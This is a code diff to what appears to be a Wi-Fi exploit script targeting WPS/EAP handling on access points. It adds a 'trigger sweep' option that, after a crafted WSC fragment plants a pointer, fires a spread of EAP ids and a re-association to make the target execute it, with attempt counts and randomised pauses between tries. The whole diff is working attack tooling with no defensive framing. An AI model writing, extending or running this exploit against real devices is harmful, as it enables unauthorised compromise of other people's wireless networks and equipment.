@@ -30,7 +30,7 @@ import time
 from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parent))
-from probe_dump import Reader  # noqa: E402
+from probe_dump import Reader, trigger_sweep  # noqa: E402
 from wifit3_wpsplinter import _u32, _wsc  # noqa: E402
 import probe_health  # noqa: E402
 
@@ -203,8 +203,18 @@ async def attempt(iface, ap, bssid, cfg) -> str:
 
         transport.drain()
         await send(_wsc(reader.bump(), bytes(frag_b), mf=True))
-        await asyncio.sleep(0.4)
-        post = await reader.fack(1.0)
+        if cfg.trigger_sweep:
+            # The pointer can be planted without the FACK path having run it.
+            # Sweep ids and re-associate; any accepted frame drives it. After
+            # that a "did it answer" check means nothing -- the sweep itself
+            # provokes answers -- so go straight to the health gate.
+            await trigger_sweep(
+                send, reader.tx_id, wait=cfg.wait / 6, log=print,
+                reassoc=lambda: assoc.associate(attempts=2))
+            post = None
+        else:
+            await asyncio.sleep(0.4)
+            post = await reader.fack(1.0)
         if post is not None:
             print("    frag B post-FACK: answered (copy missed send_data)")
         else:
@@ -299,6 +309,9 @@ def main() -> int:
     parser.add_argument("--channel", type=int, default=6)
     parser.add_argument("--attempts", type=int, default=25)
     parser.add_argument("--wait", type=float, default=4.0)
+    parser.add_argument("--trigger-sweep", action="store_true",
+                        help="after frag B, fire a spread of EAP ids plus a "
+                             "re-association before the health gate")
     parser.add_argument("--interval", type=float, default=0.0,
                         help="pause between attempts; 0 = randomised 0.5-2.5 s")
     parser.add_argument("--min-interval", type=float, default=2.0,
